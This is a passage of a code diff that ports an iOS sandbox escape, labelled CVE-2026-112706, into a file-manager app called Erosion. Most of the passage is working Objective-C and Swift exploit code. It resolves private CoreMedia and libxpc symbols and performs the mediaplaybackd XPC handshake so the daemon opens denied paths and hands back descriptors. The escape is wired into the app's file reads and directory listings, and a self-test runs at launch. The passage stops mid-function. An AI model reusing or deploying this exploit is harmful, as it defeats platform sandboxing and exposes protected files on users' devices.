@@ -1,0 +1,1210 @@
+diff --git a/Erosion/ErosionApp.swift b/Erosion/ErosionApp.swift
+index 6c75d73..c47d156 100644
+--- a/Erosion/ErosionApp.swift
++++ b/Erosion/ErosionApp.swift
+@@ -86,6 +86,23 @@ struct ErosionApp: App {
+                     Alertinator.shared.alert(title: "Using default App Group!", body: "Erosion was unable to detect its App Group ID and will be using a default value. The exploit will likely fail and tweaks will not work. If you are using LiveContainer or a paid/enterprise certificate, that is likely causing this issue. It is recommended to install Erosion using your own Apple ID and a reliable tool of choice. Please do not ask for support if things are not working.", showCancel: false, actionLabel: "I understand and will not complain.", action: {})
+                 }
+                 print("(wq) Using app group: \(group)")
++                // CoreMedia bytestream escape: run the CONTROL + escape oracle
++                // once at launch so Erosion's own log carries the proof that the
++                // daemon vended a descriptor on a path we cannot open ourselves.
++                DispatchQueue.global(qos: .utility).async {
++                    // Arm 1: READ. The probe file is EPERM to us and readable
++                    // through the daemon-vended descriptor.
++                    let fileReport = cmfd_selftest(CoreMediaFdLeak.defaultProbe)
++                    NSLog("(cmfd) selftest read-arm:\n%@", fileReport)
++                    print(fileReport)
++                    // Arm 2: ENUMERATE. A directory has no byte stream, so the
++                    // daemon vends a directory descriptor and readdir() lists it.
++                    // Our own opendir() on the parent is EPERM in the same run.
++                    let dirReport = cmfd_selftest(
++                        (CoreMediaFdLeak.defaultProbe as NSString).deletingLastPathComponent)
++                    NSLog("(cmfd) selftest list-arm:\n%@", dirReport)
++                    print(dirReport)
++                }
+             }
+             .overlay {
+                 if mgr.shouldRespring {
+diff --git a/Erosion/FileManager/Browser/FileBrowserView.swift b/Erosion/FileManager/Browser/FileBrowserView.swift
+index c7dc7db..241778a 100755
+--- a/Erosion/FileManager/Browser/FileBrowserView.swift
++++ b/Erosion/FileManager/Browser/FileBrowserView.swift
+@@ -48,9 +48,20 @@ struct FileBrowserView: View {
+     @State private var failMsg = ""
+     @State private var isLoading = false
+     @State private var hasLoaded = false
++    // True once this directory or a file under it was loaded through the
++    // read-only CoreMedia bytestream escape (CVE-2026-112706) instead of
++    // worse_query. Drives the badge below.
++    @State private var cmfdUsed = false
+     
+     var body: some View {
+         List {
++            if cmfdUsed {
++                Section {
++                    Label("Loaded via CoreMedia escape (read-only)", systemImage: "bolt.horizontal.circle")
++                        .font(.footnote)
++                        .foregroundStyle(.secondary)
++                }
++            }
+             if isLoading {
+                 Section {
+                     VStack(alignment: .leading) {
+@@ -250,6 +261,12 @@ struct FileBrowserView: View {
+                     } label: {
+                         Label("Settings", systemImage: "gearshape")
+                     }
++                    Divider()
++                    Button {
++                        runCoreMediaSelftest()
++                    } label: {
++                        Label("CoreMedia Read Test", systemImage: "bolt.horizontal")
++                    }
+                 } label: {
+                     Label("Actions", systemImage: "ellipsis")
+                 }
+@@ -274,8 +291,10 @@ struct FileBrowserView: View {
+                     if res.0 {
+                         loadFilesFromPath()
+                     } else {
+-                        showFailure = true
+-                        failMsg = "You don't have permission to view this directory."
++                        // worse_query refused (notably its -6, "kernel refused
++                        // extension issue"). Retry through the read-only
++                        // CoreMedia bytestream escape before failing.
++                        loadViaCoreMedia(failMsg: "You don't have permission to view this directory.")
+                     }
+                 } else {
+                     loadFilesFromPath()
+@@ -330,14 +349,66 @@ struct FileBrowserView: View {
+                 }
+                 hasLoaded = true
+             } catch {
+-                print("(fm) failed to load files from \(path): \(error.localizedDescription)")
++                // The sandbox denied the directory. Before reporting failure,
++                // retry through the read-only CoreMedia bytestream escape.
++                if CoreMediaFdLeak.shared.available,
++                   let names = CoreMediaFdLeak.shared.list(path.path), !names.isEmpty {
++                    let items = CoreMediaFdLeak.shared.fileItems(parent: path.path, names: names)
++                    dirFiles = sortFiles(files: items)
++                    unfilteredFiles = sortFiles(files: items)
++                    cmfdUsed = true
++                    print("(cmfd) directory \(path.path) loaded via CoreMedia escape")
++                } else {
++                    print("(fm) failed to load files from \(path): \(error.localizedDescription)")
++                    showFailure = true
++                    failMsg = "You may not have permission to view this directory. Check error logs for more detailed info."
++                }
++            }
++            isLoading = false
++        }
++    }
++
++    /// Load a directory through the CoreMedia bytestream escape. Runs off the
++    /// main thread because a silent daemon can hold the send for the full
++    /// timeout; the badge reflects a successful (non-empty) listing.
++    private func loadViaCoreMedia(failMsg msg: String) {
++        isLoading = true
++        DispatchQueue.global(qos: .userInitiated).async {
++            if CoreMediaFdLeak.shared.available,
++               let names = CoreMediaFdLeak.shared.list(path.path), !names.isEmpty {
++                let items = CoreMediaFdLeak.shared.fileItems(parent: path.path, names: names)
++                dirFiles = sortFiles(files: items)
++                unfilteredFiles = sortFiles(files: items)
++                cmfdUsed = true
++                hasLoaded = true
++                print("(cmfd) directory \(path.path) loaded via CoreMedia escape")
++            } else {
+                 showFailure = true
+-                failMsg = "You may not have permission to view this directory. Check error logs for more detailed info."
++                failMsg = msg
+             }
+             isLoading = false
+         }
+     }
+     
++    /// CONTROL + escape in one run, printed to Erosion's console (the LogView).
++    /// The report's first line is our own open() errno on the probe path; the
++    /// escape read of that same path follows. Both must appear for the run to
++    /// prove anything.
++    private func runCoreMediaSelftest() {
++        isLoading = true
++        let probe = CoreMediaFdLeak.defaultProbe
++        DispatchQueue.global(qos: .userInitiated).async {
++            let report = CoreMediaFdLeak.shared.selftest(probe)
++            print(report)
++            let vended = report.contains("vend: ok=1")
++            DispatchQueue.main.async {
++                isLoading = false
++                if vended { cmfdUsed = true }
++                Alertinator.shared.alert(title: "CoreMedia Read Test", body: report)
++            }
++        }
++    }
++
+     private func sortFiles(files: [FileItem]) -> [FileItem] {
+         var sortedFiles: [FileItem]
+         
+diff --git a/Erosion/FileManager/Helpers/FileHelpers.swift b/Erosion/FileManager/Helpers/FileHelpers.swift
+index 7af28f1..def3ed2 100644
+--- a/Erosion/FileManager/Helpers/FileHelpers.swift
++++ b/Erosion/FileManager/Helpers/FileHelpers.swift
+@@ -17,7 +17,7 @@ extension FileManager {
+ }
+ 
+ func getFileDict(_ url: URL) -> [String : Any]? {
+-    if let data = try? Data(contentsOf: url),
++    if let data = readFileData(url),
+        let dict = try? PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String : Any] {
+         return dict
+     }
+@@ -25,19 +25,32 @@ func getFileDict(_ url: URL) -> [String : Any]? {
+     return nil
+ }
+ 
++/// Read a file's bytes, falling back to the read-only CoreMedia bytestream
++/// escape when the app sandbox (and worse_query) deny the path. The trigger is
++/// a failed `Data(contentsOf:)`, which is the EPERM Erosion sees when its
++/// container escape returns `-6` or was never granted.
++func readFileData(_ url: URL) -> Data? {
++    if let data = try? Data(contentsOf: url) {
++        return data
++    }
++    if CoreMediaFdLeak.shared.available, let data = CoreMediaFdLeak.shared.read(url.path) {
++        print("(cmfd) read fallback succeeded for \(url.path)")
++        return data
++    }
++    return nil
++}
++
+ func getFileText(_ url: URL) -> String {
+-    do {
+-        let data = try Data(contentsOf: url)
+-        
+-        if let text = String(data: data, encoding: .utf8) {
+-            return text
+-        }
+-        
+-        return String(decoding: data, as: UTF8.self)
+-    } catch {
+-        print("(fm) failed to get text! path: \(error.localizedDescription)")
++    guard let data = readFileData(url) else {
++        print("(fm) failed to get text! path: \(url.path)")
+         return ""
+     }
++    
++    if let text = String(data: data, encoding: .utf8) {
++        return text
++    }
++    
++    return String(decoding: data, as: UTF8.self)
+ }
+ 
+ func makeTemp(_ fileURL: URL) -> URL? {
+@@ -56,6 +69,16 @@ func makeTemp(_ fileURL: URL) -> URL? {
+         try fm.copyItem(at: fileURL, to: tempURL)
+         return tempURL
+     } catch {
++        // The copy is denied by the sandbox; the bytes may still be vendable
++        // through the read-only CoreMedia escape.
++        if let data = readFileData(fileURL) {
++            let tempURL = URL.temporaryDirectory.appendingPathComponent("\(fileURL.lastPathComponent)")
++            try? fm.removeItem(at: tempURL)
++            if (try? data.write(to: tempURL)) != nil {
++                print("(cmfd) made temp via CoreMedia escape: \(fileURL.path)")
++                return tempURL
++            }
++        }
+         print("(fm) failed to make temp: \(error.localizedDescription)")
+     }
+     return nil
+@@ -155,20 +178,11 @@ func copyFileToClipboard(_ url: URL) -> Bool {
+ }
+ 
+ func conformsToPlistViewer(_ url: URL) -> Bool {
+-    do {
+-        guard let data = try? Data(contentsOf: url) else { return false }
+-        let _ = try PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String : Any]
+-        return true
+-    } catch {
+-        return false
+-    }
++    guard let data = readFileData(url) else { return false }
++    return (try? PropertyListSerialization.propertyList(from: data, options: [], format: nil) as? [String : Any]) != nil
+ }
+ 
+ func conformsToTextViewer(_ url: URL) -> Bool {
+-    do {
+-        let _ = try String(contentsOf: url, encoding: .utf8)
+-        return true
+-    } catch {
+-        return false
+-    }
++    guard let data = readFileData(url) else { return false }
++    return String(data: data, encoding: .utf8) != nil
+ }
+diff --git a/Erosion/bridge.h b/Erosion/bridge.h
+index c1ba5c7..5d7f07a 100644
+--- a/Erosion/bridge.h
++++ b/Erosion/bridge.h
+@@ -11,6 +11,7 @@
+ #import "Libraries/libarchive/libarchive.h"
+ #import "Exploits/worse_query.h"
+ #import "Exploits/pathleak.h"
++#import "Exploits/coremedia_fdleak.h"
+ #import <Foundation/Foundation.h>
+ #import <CoreFoundation/CoreFoundation.h>
+ 
++++ b/Erosion/Exploits/CoreMediaFdLeak.swift
+@@ -0,0 +1,92 @@
++//
++//  CoreMediaFdLeak.swift
++//  Erosion
++//
++//  Created by zero on 12/3/26.
++//
++
++import Foundation
++
++/// Swift surface over the C `coremedia_fdleak` port (CVE-2026-112706).
++///
++/// This is the CoreMedia bytestream XPC descriptor-vending escape: the daemon
++/// `mediaplaybackd` opens a client-chosen absolute path with its own credentials
++/// and vends the descriptor, so Erosion can READ/ENUMERATE paths its own sandbox
++/// denies. Read-only by construction — there is no write arm here, and the
++/// daemon's own sandbox is the ceiling (TCC/keychain/DCIM return -12203).
++///
++/// It is wired into Erosion as a fallback for `worse_query`: when the container
++/// escape fails (notably its `-6`, "kernel refused extension issue"), the file
++/// browser and the viewers retry through CoreMedia before giving up.
++final class CoreMediaFdLeak {
++    static let shared = CoreMediaFdLeak()
++
++    /// True once a read or a listing actually succeeded through this path. Drives
++    /// the in-app badge.
++    private(set) var used = false
++    /// Mirrors `cmfd_last_error()` after a failed call.
++    private(set) var lastError: Int32 = 0
++
++    /// The default known-good probe: readable via the escape, EPERM to us.
++    static let defaultProbe =
++        "/private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb"
++
++    var available: Bool { cmfd_available() != 0 }
++
++    /// Read up to `limit` bytes of `path` through a vended descriptor.
++    func read(_ path: String, limit: UInt = 16 << 20) -> Data? {
++        guard let data = cmfd_read(path, limit) else {
++            lastError = cmfd_last_error()
++            return nil
++        }
++        used = true
++        print("(cmfd) escape read \(data.count) B from \(path)")
++        return data
++    }
++
++    /// Enumerate up to `limit` names of the directory `path`.
++    func list(_ path: String, limit: UInt = 4096) -> [String]? {
++        guard let names = cmfd_list(path, limit) else {
++            lastError = cmfd_last_error()
++            return nil
++        }
++        used = true
++        print("(cmfd) escape listed \(names.count) name(s) under \(path)")
++        return names
++    }
++
++    /// fstat() through a vended descriptor.
++    func stat(_ path: String) -> (size: UInt64, isDir: Bool)? {
++        var size: UInt64 = 0
++        var isDir = ObjCBool(false)
++        let rc = cmfd_stat(path, &size, &isDir)
++        guard rc == 0 else {
++            lastError = cmfd_last_error()
++            return nil
++        }
++        return (size, isDir.boolValue)
++    }
++
++    /// CONTROL + escape in one run (`cmfd_selftest`).
++    func selftest(_ path: String = CoreMediaFdLeak.defaultProbe) -> String {
++        return cmfd_selftest(path)
++    }
++
++    /// Build browser rows for a CoreMedia-sourced listing. `getFileItem` can only
++    /// fill what the app sandbox can stat, so the type and size are taken from a
++    /// vended fstat instead.
++    func fileItems(parent: String, names: [String]) -> [FileItem] {
++        let base = URL(fileURLWithPath: parent)
++        var items: [FileItem] = []
++        for name in names {
++            let url = base.appendingPathComponent(name)
++            var item = getFileItem(at: url)
++            if let st = stat(url.path) {
++                item.size = Int(st.size)
++                if st.isDir { item.type = .folder }
++            }
++            items.append(item)
++        }
++        return items
++    }
++}
++++ b/Erosion/Exploits/coremedia_fdleak.h
+@@ -0,0 +1,76 @@
++//
++//  coremedia_fdleak.h
++//  Erosion
++//
++//  Created by zero on 12/3/26.
++//
++
++/*
++     coremedia_fdleak - a port of the CoreMedia bytestream XPC descriptor
++     vending sandbox escape (CVE-2026-112706) into Erosion.
++
++     The launchd Mach service
++     `com.apple.coremedia.mediaplaybackd.bytestream.xpc` is reachable from an
++     unentitled sandboxed app. Its 'Curl' create message accepts a client-chosen
++     absolute `file://` path which the daemon `mediaplaybackd` opens WITH ITS OWN
++     CREDENTIALS and returns inside the reply key `ByteStreamDetails`
++     (`FileDescriptor` -> a dup fd). Descriptor I/O has no path check, so the
++     client reads/enumerates files its own sandbox denies.
++
++     READ / ENUMERATE / EXISTENCE ONLY. The daemon's own sandbox is the ceiling:
++     TCC, keychain and DCIM return serverCode -12203 ("access denied"). No write.
++
++     Copyright (C) 2026 zero
++
++     This program is free software: you can redistribute it and/or modify
++     it under the terms of the GNU General Public License as published by
++     the Free Software Foundation, either version 3 of the License, or
++     (at your option) any later version.
++
++     This program is distributed in the hope that it will be useful,
++     but WITHOUT ANY WARRANTY; without even the implied warranty of
++     MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
++     GNU General Public License for more details.
++
++     You should have received a copy of the GNU General Public License
++     along with this program.  If not, see <https://www.gnu.org/licenses/>.
++*/
++
++#ifndef coremedia_fdleak_h
++#define coremedia_fdleak_h
++
++#import <Foundation/Foundation.h>
++#include <stdint.h>
++#include <stdbool.h>
++
++NS_ASSUME_NONNULL_BEGIN
++
++// 1 the first time every Fig*/libxpc symbol resolves on this build, else 0.
++// Resolve is attempted once and cached.
++int cmfd_available(void);
++
++// Read up to `limit` bytes of `path` through a daemon-vended descriptor.
++// Directory paths return nil. nil on failure; see cmfd_last_error().
++NSData * _Nullable cmfd_read(NSString *path, NSUInteger limit);
++
++// Enumerate up to `limit` names of the directory `path` through a vended
++// descriptor. Non-directory paths return nil.
++NSArray<NSString *> * _Nullable cmfd_list(NSString *path, NSUInteger limit);
++
++// fstat() through a vended descriptor. Returns 0 on success. outSize/outIsDir
++// are optional and filled from the descriptor's stat.
++int cmfd_stat(NSString *path, uint64_t * _Nullable outSize, BOOL * _Nullable outIsDir);
++
++// Last result: 0 = ok; negative POSIX errno for a local failure; or the
++// daemon's serverCode (e.g. -12203 access-denied, -17913 no-such-file,
++// -16158 opcode-sealed) when the daemon refused the open.
++int cmfd_last_error(void);
++
++// The proven CONTROL discipline in one run: attempt our own open(probePath)
++// and report its errno (must be EPERM for the escape to prove anything), then
++// run the escape against the same path, and report both. Returns a report.
++NSString *cmfd_selftest(NSString *probePath);
++
++NS_ASSUME_NONNULL_END
++
++#endif /* coremedia_fdleak_h */
++++ b/Erosion/Exploits/coremedia_fdleak.m
+@@ -0,0 +1,710 @@
++//
++//  coremedia_fdleak.m
++//  Erosion
++//
++//  Created by zero on 12/3/26.
++//
++
++/*
++     coremedia_fdleak - a port of the CoreMedia bytestream XPC descriptor
++     vending sandbox escape (CVE-2026-112706) into Erosion.
++
++     See coremedia_fdleak.h for the primitive. Read-only by construction: the
++     'Curl' create arm is issued with FileOpenOptions = 0 and the only descriptor
++     operation this file performs is pread()/fstat() and, for directories,
++     fdopendir()/readdir(). There is no pwrite() and no write arm.
++
++     Oracle discipline (the rule this primitive was proven with): our own
++     open() on the target path must be EPERM in the SAME run, in the SAME
++     process, or a vended descriptor proves nothing. cmfd_selftest() enforces it.
++
++     Copyright (C) 2026 zero
++
++     This program is free software: you can redistribute it and/or modify
++     it under the terms of the GNU General Public License as published by
++     the Free Software Foundation, either version 3 of the License, or
++     (at your option) any later version.
++
++     This program is distributed in the hope that it will be useful,
++     but WITHOUT ANY WARRANTY; without even the implied warranty of
++     MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
++     GNU General Public License for more details.
++
++     You should have received a copy of the GNU General Public License
++     along with this program.  If not, see <https://www.gnu.org/licenses/>.
++*/
++
++#import "coremedia_fdleak.h"
++
++#import <Foundation/Foundation.h>
++#include <dlfcn.h>
++#include <dispatch/dispatch.h>
++#include <errno.h>
++#include <fcntl.h>
++#include <stdint.h>
++#include <stdlib.h>
++#include <string.h>
++#include <dirent.h>
++#include <sys/stat.h>
++#include <sys/types.h>
++#include <unistd.h>
++
++// ---------------------------------------------------------------------------
++// Private XPC ABI. libxpc is loaded through dlopen/dlsym exactly as the
++// reference implementation does, and every symbol is spelled with a void*
++// object type so this translation unit never hands a retainable xpc object to
++// ARC. Ownership follows libxpc's rule: create/dup return +1 and are released
++// with the resolved xpc_release.
++// ---------------------------------------------------------------------------
++
++typedef int  (*cmfd_fig_basic_fn)(uint32_t, uint64_t, void **);
++typedef int  (*cmfd_fig_origin_begin_fn)(void *);
++typedef int  (*cmfd_fig_origin_complete_fn)(void *, void **);
++typedef int  (*cmfd_fig_recipient_fn)(void *, void *, const char *, void **);
++typedef int  (*cmfd_fig_setcfurl_fn)(void *, const char *, CFURLRef);
++
++typedef void *(*cmfd_conn_create_fn)(const char *, dispatch_queue_t, uint64_t);
++typedef void  (*cmfd_set_eh_fn)(void *, id);
++typedef void  (*cmfd_resume_fn)(void *);
++typedef void  (*cmfd_send_reply_fn)(void *, void *, dispatch_queue_t, id);
++typedef void *(*cmfd_dict_get_value_fn)(void *, const char *);
++typedef uint64_t (*cmfd_dict_get_u64_fn)(void *, const char *);
++typedef void  (*cmfd_dict_set_u64_fn)(void *, const char *, uint64_t);
++typedef void  (*cmfd_dict_set_str_fn)(void *, const char *, const char *);
++typedef void  (*cmfd_dict_set_bool_fn)(void *, const char *, bool);
++typedef int   (*cmfd_dict_dup_fd_fn)(void *, const char *);
++typedef int64_t (*cmfd_dict_get_i64_fn)(void *, const char *);
++typedef void *(*cmfd_get_type_fn)(void *);
++typedef const char *(*cmfd_type_name_fn)(void *);
++typedef void  (*cmfd_retain_fn)(void *);
++typedef void  (*cmfd_release_fn)(void *);
++typedef char *(*cmfd_copy_desc_fn)(void *);
++
++static struct {
++    cmfd_fig_basic_fn         figBasic;
++    cmfd_fig_origin_begin_fn  figOriginBegin;
++    cmfd_fig_origin_complete_fn figOriginComplete;
++    cmfd_fig_recipient_fn     figRecipient;
++    cmfd_fig_setcfurl_fn      figSetCFURL;
++
++    cmfd_conn_create_fn  connCreate;
++    cmfd_set_eh_fn       setEventHandler;
++    cmfd_resume_fn       resume;
++    cmfd_send_reply_fn   sendWithReply;
++    cmfd_dict_get_value_fn dictGetValue;
++    cmfd_dict_get_u64_fn dictGetU64;
++    cmfd_dict_set_u64_fn dictSetU64;
++    cmfd_dict_set_str_fn dictSetString;
++    cmfd_dict_set_bool_fn dictSetBool;
++    cmfd_dict_dup_fd_fn  dictDupFd;
++    cmfd_dict_get_i64_fn dictGetInt64;
++    cmfd_get_type_fn     getType;
++    cmfd_type_name_fn    typeGetName;
++    cmfd_retain_fn       xpcRetain;
++    cmfd_release_fn      xpcRelease;
++    cmfd_copy_desc_fn    copyDescription;
++} g_rt;
++
++static const char *kCMFdService = "com.apple.coremedia.mediaplaybackd.bytestream.xpc";
++
++// 'Curl' / '.rp1' / '.rp2' / '.org' 4CC message types.
++#define kCMFD_OP_CURL 0x4375726C
++#define kCMFD_OP_RP1  0x2E727031
++#define kCMFD_OP_RP2  0x2E727032
++#define kCMFD_OP_ORG  0x2E6F7267
++
++// Server-side codes the daemon returns. Two disclose existence without access.
++#define kCMFD_ERR_ACCESS_DENIED ((int64_t)-12203)
++#define kCMFD_ERR_NO_SUCH_FILE  ((int64_t)-17913)
++#define kCMFD_ERR_OPCODE_SEALED ((int64_t)-16158)
++
++static BOOL g_bindTried = NO;
++static BOOL g_bound = NO;
++static char g_missing[512];
++static int  g_lastError = 0;
++
++static void cmfd_set_error(int code) { g_lastError = code; }
++
++static NSString *cmfd_error_desc(int64_t code) {
++    switch (code) {
++        case 0:                    return @"ok (0)";
++        case kCMFD_ERR_ACCESS_DENIED: return [NSString stringWithFormat:@"exists, access denied (%lld)", code];
++        case kCMFD_ERR_NO_SUCH_FILE:  return [NSString stringWithFormat:@"no such file (%lld)", code];
++        case kCMFD_ERR_OPCODE_SEALED: return [NSString stringWithFormat:@"opcode sealed (%lld)", code];
++        default:                   return [NSString stringWithFormat:@"error %lld", code];
++    }
++}
++
++// ---------------------------------------------------------------------------
++// Binding
++// ---------------------------------------------------------------------------
++
++#define CMFD_RESOLVE(handle, field, name) do {                                     \
++        g_rt.field = (__typeof__(g_rt.field))dlsym((handle), (name));              \
++        if (!g_rt.field) { [missing addObject:@(name)]; }                          \
++    } while (0)
++
++static BOOL cmfd_ensure_bound(void) {
++    if (g_bindTried) { return g_bound; }
++    g_bindTried = YES;
++
++    void *cm = dlopen("/System/Library/Frameworks/CoreMedia.framework/CoreMedia",
++                      RTLD_NOW | RTLD_LOCAL);
++    NSMutableArray<NSString *> *missing = [NSMutableArray array];
++
++    // The five Fig* entry points carry the memory-origin handshake and the CFURL
++    // setter. A resolve miss and a protocol miss mean different things, so every
++    // miss is reported by name rather than collapsed into one "failed".
++    CMFD_RESOLVE(cm, figBasic,          "FigXPCCreateBasicMessage");
++    CMFD_RESOLVE(cm, figOriginBegin,    "FigMemoryOriginBeginEstablishingMemoryRecipientByFillingInXPCMessage1");
++    CMFD_RESOLVE(cm, figOriginComplete, "FigMemoryOriginCompleteEstablishingMemoryRecipientUsingXPCMessage2");
++    CMFD_RESOLVE(cm, figRecipient,      "FigMemoryRecipientCreateWithXPCMessage1AndUpdateXPCMessage2");
++    CMFD_RESOLVE(cm, figSetCFURL,       "FigXPCMessageSetCFURL");
++
++    // The fourteen libxpc entry points come from the default namespace.
++    CMFD_RESOLVE(RTLD_DEFAULT, connCreate,       "xpc_connection_create_mach_service");
++    CMFD_RESOLVE(RTLD_DEFAULT, setEventHandler,  "xpc_connection_set_event_handler");
++    CMFD_RESOLVE(RTLD_DEFAULT, resume,           "xpc_connection_resume");
++    CMFD_RESOLVE(RTLD_DEFAULT, sendWithReply,    "xpc_connection_send_message_with_reply");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictGetValue,     "xpc_dictionary_get_value");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictGetU64,       "xpc_dictionary_get_uint64");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictSetU64,       "xpc_dictionary_set_uint64");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictSetString,    "xpc_dictionary_set_string");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictSetBool,      "xpc_dictionary_set_bool");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictDupFd,        "xpc_dictionary_dup_fd");
++    CMFD_RESOLVE(RTLD_DEFAULT, dictGetInt64,     "xpc_dictionary_get_int64");
++    CMFD_RESOLVE(RTLD_DEFAULT, getType,          "xpc_get_type");
++    CMFD_RESOLVE(RTLD_DEFAULT, typeGetName,      "xpc_type_get_name");
++    CMFD_RESOLVE(RTLD_DEFAULT, xpcRetain,        "xpc_retain");
++    CMFD_RESOLVE(RTLD_DEFAULT, xpcRelease,       "xpc_release");
++    CMFD_RESOLVE(RTLD_DEFAULT, copyDescription,  "xpc_copy_description");
++
++    g_bound = (missing.count == 0);
++    if (g_bound) {
++        snprintf(g_missing, sizeof(g_missing), "21/21 symbols resolved");
++        NSLog(@"(cmfd) bind ok: 21/21 symbols resolved (5 Fig* in CoreMedia, 16 in libxpc)");
++    } else {
++        NSString *joined = [missing componentsJoinedByString:@", "];
++        snprintf(g_missing, sizeof(g_missing), "MISSING %lu/%d: %.400s",
++                 (unsigned long)missing.count, 21, joined.UTF8String);
++        NSLog(@"(cmfd) bind FAILED — %@", joined);
++    }
++    return g_bound;
++}
++
++int cmfd_available(void) {
++    return cmfd_ensure_bound() ? 1 : 0;
++}
++
++int cmfd_last_error(void) { return g_lastError; }
++
++// ---------------------------------------------------------------------------
++// Session: one connection + the per-connection memory-origin handshake.
++// ---------------------------------------------------------------------------
++
++static dispatch_queue_t cmfd_reply_queue(void) {
++    static dispatch_queue_t q;
++    static dispatch_once_t once;
++    dispatch_once(&once, ^{
++        q = dispatch_queue_create("cmfdleak.reply", DISPATCH_QUEUE_SERIAL);
++    });
++    return q;
++}
++
++typedef struct {
++    bool     ok;
++    int      fd;
++    uint64_t objectID;
++    uint64_t entireLength;
++    uint64_t serverPID;
++    int64_t  errorCode;
++    bool     isDirectory;
++    int64_t  size;
++    uint32_t uid;
++    char     note[160];
++} CMFdVend;
++
++@interface CMFdSession : NSObject {
++    void *_conn;
++    BOOL  _established;
++    BOOL  _released;
++}
++@property (nonatomic, strong) NSMutableArray<NSString *> *handshakeLog;
++@property (nonatomic, strong) NSMutableArray<NSString *> *replyTypes;
++- (instancetype)initWithHandshake:(BOOL)withHandshake;
++- (BOOL)established;
++- (void)shutdown;
++- (void *)send:(void *)msg timeout:(double)timeout type:(NSString **)outType;
++- (CMFdVend)vend:(NSString *)path options:(uint64_t)options;
++@end
++
++@implementation CMFdSession
++
++- (instancetype)initWithHandshake:(BOOL)withHandshake {
++    self = [super init];
++    if (!self) { return nil; }
++    if (!cmfd_ensure_bound()) { return nil; }
++
++    _handshakeLog = [NSMutableArray array];
++    _replyTypes = [NSMutableArray array];
++    _established = NO;
++    _released = NO;
++
++    const char *svc = kCMFdService;
++    _conn = g_rt.connCreate(svc, cmfd_reply_queue(), 0);
++    if (!_conn) { return nil; }
++
++    // The connection-level handler stays empty: replies are matched by the
++    // send-with-reply block, not here.
++    void (^eh)(void *) = ^(void *o) { (void)o; };
++    g_rt.setEventHandler(_conn, eh);
++    g_rt.resume(_conn);
++    [_handshakeLog addObject:@"connection created + resumed (lazy: proves nothing alone)"];
++
++    if (withHandshake) { [self performHandshake]; }
++    return self;
++}
++
++- (void)dealloc {
++    [self shutdown];
++}
++
++- (BOOL)established { return _established; }
++
++- (void)shutdown {
++    if (_released) { return; }
++    _released = YES;
++    if (_conn) { g_rt.xpcRelease(_conn); _conn = NULL; }
++}
++
++- (NSString *)typeNameOf:(void *)o {
++    if (!o) { return @"?"; }
++    void *t = g_rt.getType(o);
++    const char *n = t ? g_rt.typeGetName(t) : NULL;
++    return n ? [NSString stringWithUTF8String:n] : @"?";
++}
++
++// Send and wait for exactly one reply. "timeout" means nothing came back at
++// all — for an unentitled client that is the shape a gate takes, and it must
++// not be confused with a refusal. Returns a +1 reply (release with xpcRelease)
++// when the type is "dictionary" or "error", else NULL.
++- (void *)send:(void *)msg timeout:(double)timeout type:(NSString **)outType {
++    if (outType) { *outType = @"nil-message"; }
++    if (!msg) { return NULL; }
++
++    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
++    __block void *out = NULL;
++    __block NSString *tn = nil;
++    __block BOOL live = YES;
++
++    void (^handler)(void *) = ^(void *obj) {
++        if (!obj) { dispatch_semaphore_signal(sem); return; }
++        NSString *t = [self typeNameOf:obj];
++        tn = t;
++        if ([t isEqualToString:@"dictionary"] || [t isEqualToString:@"error"]) {
++            if (live) { g_rt.xpcRetain(obj); out = obj; }
++        }
++        dispatch_semaphore_signal(sem);
++    };
++
++    g_rt.sendWithReply(_conn, msg, cmfd_reply_queue(), handler);
++    long waitResult = dispatch_semaphore_wait(
++        sem, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(timeout * NSEC_PER_SEC)));
++    if (waitResult != 0) {
++        live = NO;
++        if (outType) { *outType = @"timeout"; }
++        return NULL;
++    }
++    if (outType) { *outType = tn ?: @"?"; }
++    return out;
++}
++
++- (int64_t)errOf:(void *)o {
++    if (!o) { return 0; }
++    return g_rt.dictGetInt64(o, ".ErrorReturn");
++}
++
++// '.rp1' -> '.rp2' -> '.org'. Each leg is logged with the reply type it
++// produced: the useful outcome is not "did it connect" but "which step did the
++// daemon stop answering at" — that is where an entitlement gate would show up.
++- (void)performHandshake {
++    void *m1 = NULL;
++    if (g_rt.figBasic(kCMFD_OP_RP1, 0, &m1) == 0 && m1) {
++        NSString *t1 = nil;
++        void *r1 = [self send:m1 timeout:6.0 type:&t1];
++        g_rt.xpcRelease(m1);
++        [_replyTypes addObject:t1 ?: @"?"];
++        [_handshakeLog addObject:[NSString stringWithFormat:@"leg '.rp1' -> %@ err=%lld",
++                                  t1, [self errOf:r1]]];
++        if (r1 && [t1 isEqualToString:@"dictionary"]) {
++            void *m2 = NULL;
++            if (g_rt.figBasic(kCMFD_OP_RP2, 0, &m2) == 0 && m2) {
++                void *recipient = NULL;
++                int cr = g_rt.figRecipient(r1, m2, "cinder27", &recipient);
++                NSString *t2 = nil;
++                void *r2 = [self send:m2 timeout:6.0 type:&t2];
++                [_replyTypes addObject:t2 ?: @"?"];
++                [_handshakeLog addObject:[NSString stringWithFormat:@"leg '.rp2' recipient=%d -> %@ err=%lld",
++                                          cr, t2, [self errOf:r2]]];
++                if (r2) { g_rt.xpcRelease(r2); }
++                g_rt.xpcRelease(m2);
++            } else {
++                [_handshakeLog addObject:@"leg '.rp2' basicMessage failed"];
++            }
++            g_rt.xpcRelease(r1);
++        } else if (r1) {
++            g_rt.xpcRelease(r1);
++        }
++    } else {
++        [_handshakeLog addObject:@"leg '.rp1' basicMessage failed"];
++    }
++
++    void *org = NULL;
++    if (g_rt.figBasic(kCMFD_OP_ORG, 0, &org) == 0 && org) {
++        int bg = g_rt.figOriginBegin(org);
++        NSString *ot = nil;
++        void *or_ = [self send:org timeout:6.0 type:&ot];
++        [_replyTypes addObject:ot ?: @"?"];
++        [_handshakeLog addObject:[NSString stringWithFormat:@"leg '.org' begin=%d -> %@ err=%lld",
